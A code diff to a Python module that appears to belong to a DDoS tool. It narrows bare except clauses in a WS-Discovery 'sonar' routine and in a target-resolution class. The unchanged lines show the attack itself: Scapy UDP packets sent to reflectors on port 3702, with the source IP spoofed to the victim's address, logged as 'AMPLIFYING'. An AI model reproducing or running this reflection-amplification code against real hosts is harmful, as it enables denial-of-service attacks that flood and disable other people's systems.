@@ -57,9 +57,9 @@ def sonarize(ip, rounds):
                     packet = IP(dst=r, src=ip) / UDP(sport=sport, dport=3702) / Raw(load=soap)
                     send(packet, verbose=0)
                     print("[Info] [AI] [SONAR] Pinged 'sonar' ["+str(n)+"] IS INTERACTING WITH ["+r+"] -> [AMPLIFYING!]")
-                except:
+                except (OSError, socket.error, ssl.SSLError, Scapy_Exception):
                     print("[Info] [AI] [SONAR] Pinged 'sonar' ["+str(n)+"] FAILED to reach ["+r+"] -> [PASSING!]")
-    except:
+    except Exception:  # was: bare except
         print("[Error] [AI] [SONAR] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class WSDISCO(object):
@@ -71,7 +71,7 @@ class WSDISCO(object):
             target = target.replace('https://','')
         try:
             ip = socket.gethostbyname(target)
-        except:
+        except (OSError, socket.error, ssl.SSLError):
             try:
                 import dns.resolver
                 r = dns.resolver.Resolver()
@@ -80,7 +80,7 @@ class WSDISCO(object):
                 a = r.resolve(url.netloc, "A")
                 for rd in a:
                     ip = str(rd)
-            except:
+            except Exception:  # was: bare except
                 ip = target
         if ip == "127.0.0.1" or ip == "localhost":
             print("[Info] [AI] [SONAR] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
